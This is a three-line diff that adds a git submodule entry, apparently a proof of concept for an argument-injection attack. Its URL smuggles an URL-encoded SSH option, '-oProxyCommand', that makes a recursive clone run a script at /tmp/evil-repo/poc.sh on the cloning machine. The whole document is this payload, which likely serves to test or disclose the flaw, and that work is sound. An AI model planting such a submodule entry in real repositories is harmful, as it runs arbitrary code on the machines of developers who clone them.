@@ -1,0 +1,3 @@
+[submodule "foo"]
+    path = foo
+    url = ssh://-oProxyCommand%3dsource%20/tmp/evil-repo/poc.sh%0anothing@foo.example.com/foo
